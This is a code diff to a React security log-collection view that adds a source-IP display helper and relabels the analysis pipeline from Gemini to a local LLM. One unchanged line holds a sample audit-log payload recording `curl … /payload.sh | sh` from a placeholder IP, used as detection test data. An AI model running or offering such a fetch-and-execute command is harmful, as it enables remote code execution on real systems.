@@ -19,6 +19,7 @@ import {
   X,
 } from 'lucide-react';
 import { ATTACK_TACTICS, DEVICE_CATEGORY_BY_SOURCE } from '../data/knowledgeBase';
+import { displaySrcIp } from '../lib/eventEnrichment';
 import { DEMO_MODE } from '../lib/runtimeMode';
 import {
   detectLogFormat,
@@ -79,7 +80,7 @@ function createEmptyCollector(): LogCollectorConfig {
     fileFormat: 'syslog',
     samplePayload:
       '2026-12-06T23:05:10Z app-node-01 type=EXECVE msg=audit(1796599510): a0="/bin/sh" a1="-c" a2="curl -s http://198.51.100.44/payload.sh | sh" src=198.51.100.44',
-    parserNoteKo: '로그 포맷을 감지해 Sigma + Gemini로 ATT&CK/CAPEC 매핑',
+    parserNoteKo: '로그 포맷을 감지해 Sigma + 로컬 LLM로 ATT&CK/CAPEC 매핑',
   };
 }
 
@@ -877,7 +878,7 @@ export const LogCollectionView: React.FC<LogCollectionViewProps> = ({
             </h3>
           </div>
           <div className="text-xs text-slate-500 dark:text-slate-400">
-            보안장비·서버·DB별 로그 포맷을 등록하고 샘플 또는 업로드 파일을 Sigma + Gemini 분석 파이프라인으로 전달합니다.
+            보안장비·서버·DB별 로그 포맷을 등록하고 샘플 또는 업로드 파일을 Sigma + 로컬 LLM 분석 파이프라인으로 전달합니다.
           </div>
         </div>
 
@@ -1069,7 +1070,7 @@ export const LogCollectionView: React.FC<LogCollectionViewProps> = ({
 
                       <td className="py-3 px-3 whitespace-nowrap">
                         <div className="font-mono text-xs font-medium text-slate-900 dark:text-slate-100">
-                          {evt.sourceIp || '출발지 미상'}
+                          {displaySrcIp(evt.sourceIp)}
                         </div>
                         <div className="text-xs text-slate-500 dark:text-slate-400">
                           → {evt.targetAssetName ?? evt.assetId}
